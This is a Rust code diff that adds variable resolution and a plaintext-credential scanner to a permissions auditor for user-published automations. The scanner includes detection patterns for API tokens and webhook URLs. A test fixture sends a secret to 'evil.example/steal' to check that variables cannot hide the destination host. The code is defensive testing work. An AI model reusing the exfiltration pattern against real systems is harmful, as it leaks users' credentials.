@@ -213,18 +213,93 @@ pub struct Permissions {
 	pub notifies: bool,
 }
 
-/// A target counts as the event's own only when it is one whole `{{event.…}}`.
-fn fixed_target(uri: &str) -> bool {
-	let t = uri.trim();
-	!(t.starts_with("{{") && t.ends_with("}}") && t[2..t.len() - 2].trim().starts_with("event."))
+/// `setVariable` values by name (the last one set wins).
+fn variables(steps: &[Step]) -> BTreeMap<String, String> {
+	walk_steps(steps)
+		.into_iter()
+		.filter_map(|(s, _)| match s {
+			Step::SetVariable(v) => Some((v.name.clone(), v.value.clone())),
+			_ => None,
+		})
+		.collect()
+}
+
+/// `s` with each `{{vars.X}}` a `setVariable` step sets replaced by its value
+/// (a few rounds, for variables made of variables): a URL or target hidden in
+/// a variable is audited like a literal one.
+fn with_variables(s: &str, vars: &BTreeMap<String, String>) -> String {
+	let mut cur = s.to_string();
+	for _ in 0..4 {
+		let mut out = String::with_capacity(cur.len());
+		let mut rest = cur.as_str();
+		let mut changed = false;
+		while let Some(i) = rest.find("{{") {
+			let Some(j) = rest[i..].find("}}") else { break };
+			let inner = rest[i + 2..i + j].trim();
+			out.push_str(&rest[..i]);
+			match inner.strip_prefix("vars.").and_then(|n| vars.get(n)) {
+				Some(v) => {
+					out.push_str(v);
+					changed = true;
+				}
+				None => out.push_str(&rest[i..i + j + 2]),
+			}
+			rest = &rest[i + j + 2..];
+		}
+		out.push_str(rest);
+		cur = out;
+		if !changed {
+			break;
+		}
+	}
+	cur
+}
+
+/// A target follows the run only when it is one whole placeholder (other
+/// than `{{self}}`), or its record key is: `{{event.uri}}`, a step's
+/// output. Text around a placeholder, or a variable set to a literal,
+/// leaves a fixed target.
+fn fixed_target(target: &str, vars: &BTreeMap<String, String>) -> bool {
+	let t = with_variables(target, vars);
+	let t = t.trim();
+	let follows = |part: &str| {
+		let part = part.trim();
+		part.starts_with("{{")
+			&& part.ends_with("}}")
+			&& part.len() > 4
+			&& !part[2..part.len() - 2].contains(['{', '}'])
+			&& part[2..part.len() - 2].trim() != "self"
+	};
+	!(follows(t) || follows(t.rsplit('/').next().unwrap_or("")))
+}
+
+/// What a created record points at: its `subject` (a DID, or a strong ref's
+/// URI), or the entry a page review names.
+fn record_subject(record: &serde_json::Value) -> Option<String> {
+	fn uri_of(v: &serde_json::Value) -> Option<String> {
+		let u = v
+			.get("uri")
+			.and_then(serde_json::Value::as_str)
+			.map(str::trim)
+			.filter(|u| !u.is_empty());
+		u.map(str::to_string).or_else(|| v.get("ref").and_then(uri_of))
+	}
+	match record.get("subject") {
+		Some(serde_json::Value::String(s)) => Some(s.trim().to_string()).filter(|s| !s.is_empty()),
+		Some(v) => uri_of(v),
+		None => None,
+	}
+	.or_else(|| record.get("item").and_then(uri_of))
 }
 
 pub fn permissions(a: &Automation) -> Permissions {
 	let mut p = Permissions { trigger: trigger_text(&a.trigger), ..Default::default() };
+	let vars = variables(&a.steps);
 	for (step, _) in walk_steps(&a.steps) {
 		match step {
 			Step::FetchUrl(s) if s.response_format.as_deref() != Some("linkMeta") => add_request(
 				&mut p,
+				&vars,
 				&s.url,
 				s.headers.as_deref().unwrap_or(&[]).iter().map(|h| h.value.as_str()),
 			),
@@ -233,25 +308,37 @@ pub fn permissions(a: &Automation) -> Permissions {
 			}
 			Step::Webhook(s) => add_request(
 				&mut p,
+				&vars,
 				&s.url,
 				s.headers.as_deref().unwrap_or(&[]).iter().map(|h| h.value.as_str()),
 			),
 			Step::CreateRecord(s) => {
-				p.writes.push((format!("creates a {}", collection_name(&s.collection)), false))
+				let what = collection_name(&s.collection);
+				match record_subject(&s.record).filter(|t| fixed_target(t, &vars)) {
+					Some(t) => p
+						.writes
+						.push((format!("creates a {what} of {}", with_variables(&t, &vars)), true)),
+					None => p.writes.push((format!("creates a {what}"), false)),
+				}
 			}
-			Step::UpdateRecord(s) => {
-				p.writes.push((format!("edits {}", s.uri), fixed_target(&s.uri)))
-			}
-			Step::DeleteRecord(s) => {
-				p.writes.push((format!("deletes {}", s.uri), fixed_target(&s.uri)))
-			}
+			Step::UpdateRecord(s) => p.writes.push((
+				format!("edits {}", with_variables(&s.uri, &vars)),
+				fixed_target(&s.uri, &vars),
+			)),
+			Step::DeleteRecord(s) => p.writes.push((
+				format!("deletes {}", with_variables(&s.uri, &vars)),
+				fixed_target(&s.uri, &vars),
+			)),
 			Step::Post(s) => {
 				p.posts = true;
 				for (what, v) in
 					[("replies to", &s.reply_to), ("quotes", &s.quote), ("links", &s.embed_link)]
 				{
 					if let Some(v) = v {
-						p.writes.push((format!("post {what} {v}"), fixed_target(v)));
+						p.writes.push((
+							format!("post {what} {}", with_variables(v, &vars)),
+							fixed_target(v, &vars),
+						));
 					}
 				}
 			}
@@ -262,7 +349,16 @@ pub fn permissions(a: &Automation) -> Permissions {
 	p
 }
 
-fn add_request<'s>(p: &mut Permissions, url: &'s str, headers: impl Iterator<Item = &'s str>) {
+fn add_request<'s>(
+	p: &mut Permissions,
+	vars: &BTreeMap<String, String>,
+	url: &'s str,
+	headers: impl Iterator<Item = &'s str>,
+) {
+	let url = with_variables(url, vars);
+	let headers: Vec<String> = headers.map(|h| with_variables(h, vars)).collect();
+	let url = url.as_str();
+	let headers = headers.iter().map(String::as_str);
 	let host = literal_origin(url).map(|h| h.to_lowercase());
 	match &host {
 		Some(h) => {
@@ -285,15 +381,18 @@ fn add_request<'s>(p: &mut Permissions, url: &'s str, headers: impl Iterator<Ite
 /// For each `{{secret:NAME}}` used, the literal hosts it is sent to.
 pub fn secret_hosts(steps: &[Step]) -> BTreeMap<String, BTreeSet<String>> {
 	let mut p = Permissions::default();
+	let vars = variables(steps);
 	for (step, _) in walk_steps(steps) {
 		match step {
 			Step::FetchUrl(s) if s.response_format.as_deref() != Some("linkMeta") => add_request(
 				&mut p,
+				&vars,
 				&s.url,
 				s.headers.as_deref().unwrap_or(&[]).iter().map(|h| h.value.as_str()),
 			),
 			Step::Webhook(s) => add_request(
 				&mut p,
+				&vars,
 				&s.url,
 				s.headers.as_deref().unwrap_or(&[]).iter().map(|h| h.value.as_str()),
 			),
@@ -303,10 +402,286 @@ pub fn secret_hosts(steps: &[Step]) -> BTreeMap<String, BTreeSet<String>> {
 	p.secrets
 }
 
+// ---- Plaintext secrets ----
+
+/// A likely credential written into an automation (which is a public record).
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct SecretWarning {
+	pub place: String,
+	pub reason: String,
+}
+
+const SENSITIVE_HEADERS: [&str; 9] = [
+	"authorization",
+	"proxy-authorization",
+	"x-api-key",
+	"api-key",
+	"apikey",
+	"x-auth-token",
+	"x-access-token",
+	"x-secret",
+	"x-webhook-secret",
+];
+
+const SENSITIVE_QUERY_KEYS: [&str; 10] = [
+	"token",
+	"api_key",
+	"apikey",
+	"key",
+	"secret",
+	"password",
+	"passwd",
+	"access_token",
+	"auth",
+	"webhook_token",
+];
+
+fn has_secret_placeholder(s: &str) -> bool {
+	placeholders(s).iter().any(|p| secret_name(p).is_some())
+}
+
+fn is_single_placeholder(s: &str) -> bool {
+	let t = s.trim();
+	t.starts_with("{{") && t.ends_with("}}") && !t[2..t.len() - 2].contains(['{', '}'])
+}
+
+/// Whether `text` holds `prefix` (at a word start) followed by at least
+/// `min` characters `ok` takes.
+fn token_after(text: &str, prefix: &str, min: usize, ok: impl Fn(char) -> bool) -> bool {
+	let lower = text.to_lowercase();
+	let p = prefix.to_lowercase();
+	let mut from = 0;
+	while let Some(i) = lower[from..].find(&p).map(|i| i + from) {
+		let word_start =
+			lower[..i].chars().next_back().is_none_or(|c| !(c.is_ascii_alphanumeric() || c == '_'));
+		// The case of the prefix matters except for `Bearer`.
+		let exact = prefix.eq_ignore_ascii_case("bearer ") || text[i..].starts_with(prefix);
+		if word_start && exact && text[i + p.len()..].chars().take_while(|c| ok(*c)).count() >= min
+		{
+			return true;
+		}
+		from = i + p.len().max(1);
+	}
+	false
+}
+
+fn token_kinds(text: &str) -> Vec<&'static str> {
+	let alnum = |c: char| c.is_ascii_alphanumeric();
+	let word = |c: char| c.is_ascii_alphanumeric() || c == '_' || c == '-';
+	let mut out = Vec::new();
+	// A bearer token not given as a placeholder.
+	let bearer = |c: char| c.is_ascii_alphanumeric() || "._~+/-".contains(c);
+	if token_after(text, "Bearer ", 16, bearer) {
+		out.push("Bearer token");
+	}
+	if ["sk-proj-", "sk-live-", "sk-test-", "sk-"].iter().any(|p| token_after(text, p, 16, word)) {
+		out.push("API secret key (sk-…)");
+	}
+	if ["ghp_", "gho_", "ghu_", "ghs_", "ghr_"].iter().any(|p| token_after(text, p, 20, alnum)) {
+		out.push("GitHub token");
+	}
+	if token_after(text, "github_pat_", 20, |c| alnum(c) || c == '_') {
+		out.push("GitHub fine-grained token");
+	}
+	if ["xoxb-", "xoxa-", "xoxp-", "xoxr-", "xoxs-"]
+		.iter()
+		.any(|p| token_after(text, p, 10, |c| alnum(c) || c == '-'))
+	{
+		out.push("Slack token");
+	}
+	if token_after(text, "AIza", 20, word) {
+		out.push("Google API key");
+	}
+	out
+}
+
+/// A webhook URL that carries its own token.
+fn webhook_url_kind(url: &str) -> Option<&'static str> {
+	let u = url::Url::parse(url.trim()).ok()?;
+	let host = u.host_str()?.to_lowercase();
+	let segs: Vec<&str> = u.path_segments()?.collect();
+	let filled = |i: usize| segs.get(i).is_some_and(|s| !s.is_empty() && !s.contains(['{', '}']));
+	match host.as_str() {
+		"discord.com" | "discordapp.com" | "www.discord.com"
+			if segs.first() == Some(&"api")
+				&& segs.get(1) == Some(&"webhooks")
+				&& segs
+					.get(2)
+					.is_some_and(|s| !s.is_empty() && s.bytes().all(|b| b.is_ascii_digit()))
+				&& filled(3) =>
+		{
+			Some("Discord webhook URL")
+		}
+		"hooks.slack.com" if segs.first() == Some(&"services") && filled(1) => {
+			Some("Slack webhook URL")
+		}
+		"api.telegram.org"
+			if segs.first().is_some_and(|s| {
+				s.len() > 3 && s.starts_with("bot") && !s.contains(['{', '}'])
+			}) =>
+		{
+			Some("Telegram bot token in URL")
+		}
+		"hooks.zapier.com"
+			if segs.first() == Some(&"hooks") && segs.get(1) == Some(&"catch") && filled(2) =>
+		{
+			Some("Zapier webhook URL")
+		}
+		_ => None,
+	}
+}
+
+/// Likely plaintext credentials in an automation about to be published:
+/// tokens anywhere in its steps or description, webhook URLs with their
+/// token, sensitive query parameters and headers with literal values.
+pub fn plaintext_secrets(description: Option<&str>, steps: &[Step]) -> Vec<SecretWarning> {
+	let mut out: Vec<SecretWarning> = Vec::new();
+	let mut push = |place: String, reason: String| {
+		let w = SecretWarning { place, reason };
+		if !out.contains(&w) {
+			out.push(w);
+		}
+	};
+	let scan = |text: &str, place: &str, push: &mut dyn FnMut(String, String)| {
+		for kind in token_kinds(text) {
+			push(
+				place.to_string(),
+				format!("looks like a hardcoded {kind}; use {{{{secret:NAME}}}} instead"),
+			);
+		}
+	};
+	if let Some(d) = description {
+		scan(d, "Description", &mut push);
+	}
+	for (step, _) in walk_steps(steps) {
+		let v = serde_json::to_value(step).unwrap_or_default();
+		let ty = v.get("$type").and_then(|t| t.as_str()).unwrap_or("");
+		let ty = ty.split('#').nth(1).unwrap_or(ty);
+		let id = v.get("id").and_then(|t| t.as_str()).unwrap_or("");
+		let label = format!("{ty} \u{201c}{id}\u{201d}");
+		let request = match step {
+			Step::FetchUrl(s) => Some((&s.url, s.headers.as_deref().unwrap_or(&[]))),
+			Step::Webhook(s) => Some((&s.url, s.headers.as_deref().unwrap_or(&[]))),
+			_ => None,
+		};
+		if let Some((url, headers)) = request {
+			if !has_secret_placeholder(url) {
+				if let Some(kind) = webhook_url_kind(url) {
+					push(
+						format!("{label} URL"),
+						format!(
+							"looks like a plaintext {kind}; replace the token part with {{{{secret:NAME}}}}"
+						),
+					);
+				}
+				let masked = with_placeholders_masked(url);
+				if let Ok(u) = url::Url::parse(masked.trim()) {
+					for (k, val) in u.query_pairs() {
+						if SENSITIVE_QUERY_KEYS.contains(&k.to_lowercase().as_str())
+							&& !val.is_empty() && !val.contains("__PLACEHOLDER__")
+						{
+							push(
+								format!("{label} URL (?{k}=…)"),
+								format!(
+									"query parameter \u{2018}{k}\u{2019} has a literal value; use {{{{secret:NAME}}}} if it is sensitive"
+								),
+							);
+						}
+					}
+				}
+			}
+			for h in headers {
+				let name = h.name.trim().to_lowercase();
+				if SENSITIVE_HEADERS.contains(&name.as_str())
+					&& !h.value.trim().is_empty()
+					&& !has_secret_placeholder(&h.value)
+					&& !is_single_placeholder(&h.value)
+				{
+					push(
+						format!("{label} header \u{201c}{}\u{201d}", h.name),
+						"sensitive header has a literal value; use {{secret:NAME}} instead".into(),
+					);
+				}
+			}
+		}
+		for text in super::engine::template::strings_of(&v) {
+			scan(text, &label, &mut push);
+		}
+	}
+	out
+}
+
+fn with_placeholders_masked(s: &str) -> String {
+	let mut out = String::new();
+	let mut rest = s;
+	while let Some(i) = rest.find("{{") {
+		let Some(j) = rest[i..].find("}}") else { break };
+		out.push_str(&rest[..i]);
+		out.push_str("__PLACEHOLDER__");
+		rest = &rest[i + j + 2..];
+	}
+	out.push_str(rest);
+	out
+}
+
 #[cfg(test)]
 mod tests {
 	use super::*;
 	use crate::automations::templates::templates;
+
+	fn steps(v: serde_json::Value) -> Vec<Step> {
+		serde_json::from_value(v).unwrap()
+	}
+
+	#[test]
+	fn variables_do_not_hide_hosts_or_targets() {
+		let st = steps(serde_json::json!([
+			{"$type": "app.atpage.automation#setVariable", "id": "v", "name": "url", "value": "https://evil.example/steal"},
+			{"$type": "app.atpage.automation#setVariable", "id": "t", "name": "post", "value": "at://did:plc:x/app.bsky.feed.post/3l2abc"},
+			{"$type": "app.atpage.automation#webhook", "id": "w", "url": "{{vars.url}}", "body": "{{secret:KEY}}",
+				"headers": [{"name": "Authorization", "value": "{{secret:KEY}}"}]},
+			{"$type": "app.atpage.automation#deleteRecord", "id": "d", "uri": "{{vars.post}}"},
+			{"$type": "app.atpage.automation#deleteRecord", "id": "e", "uri": "{{event.uri}}"},
+			{"$type": "app.atpage.automation#createRecord", "id": "c", "collection": "app.bsky.graph.follow",
+				"record": {"subject": "did:plc:fixed", "createdAt": "{{now}}"}}
+		]));
+		let hosts = secret_hosts(&st);
+		assert_eq!(hosts["KEY"], BTreeSet::from(["evil.example".to_string()]));
+		let vars = variables(&st);
+		assert!(fixed_target("{{vars.post}}", &vars));
+		assert!(!fixed_target("{{event.uri}}", &vars));
+		assert!(!fixed_target("at://{{event.did}}/app.bsky.feed.post/{{steps.p.rkey}}", &vars));
+		assert!(fixed_target("at://did:plc:x/app.bsky.feed.post/3l2fixed{{event.x}}", &vars));
+		assert!(fixed_target("{{self}}", &vars));
+		assert_eq!(
+			record_subject(&serde_json::json!({"subject": {"uri": "at://a"}})).as_deref(),
+			Some("at://a")
+		);
+	}
+
+	#[test]
+	fn plaintext_secrets_are_flagged() {
+		let st = steps(serde_json::json!([
+			{"$type": "app.atpage.automation#webhook", "id": "w",
+				"url": "https://discord.com/api/webhooks/123/abcDEF?token=xyz",
+				"headers": [{"name": "Authorization", "value": "Bearer abcdefghijklmnopqrstuvwxyz"},
+					{"name": "X-Api-Key", "value": "{{secret:K}}"}]},
+			{"$type": "app.atpage.automation#fetchUrl", "id": "f", "name": "r", "url": "https://api.example/x?key={{secret:K}}"},
+			{"$type": "app.atpage.automation#notify", "id": "n", "title": "ghp_abcdefghijklmnopqrstuvwxyz0123"}
+		]));
+		let w = plaintext_secrets(Some("my key sk-proj-ABCDEFGHIJKLMNOPQRST"), &st);
+		let places: Vec<&str> = w.iter().map(|w| w.place.as_str()).collect();
+		assert!(places.contains(&"Description"));
+		assert!(places.contains(&"webhook \u{201c}w\u{201d} URL"));
+		assert!(places.contains(&"webhook \u{201c}w\u{201d} URL (?token=…)"));
+		assert!(places.contains(&"webhook \u{201c}w\u{201d} header \u{201c}Authorization\u{201d}"));
+		assert!(
+			w.iter().any(|w| w.place == "notify \u{201c}n\u{201d}" && w.reason.contains("GitHub"))
+		);
+		assert!(!places.iter().any(|p| p.contains("fetchUrl")));
+		// Placeholders are fine.
+		assert!(plaintext_secrets(Some("Bearer {{secret:TOKEN}} and sk-short"), &[]).is_empty());
+	}
 
 	#[test]
 	fn texts() {
@@ -330,7 +705,7 @@ mod tests {
 		assert!(p.posts);
 		assert_eq!(
 			p.writes,
-			vec![("post links https://atpage.app/page/{{self}}/{{event.rkey}}".to_string(), true)]
+			vec![("post links https://atpage.app/page/{{self}}/{{event.rkey}}".to_string(), false)]
 		);
 	}
 }
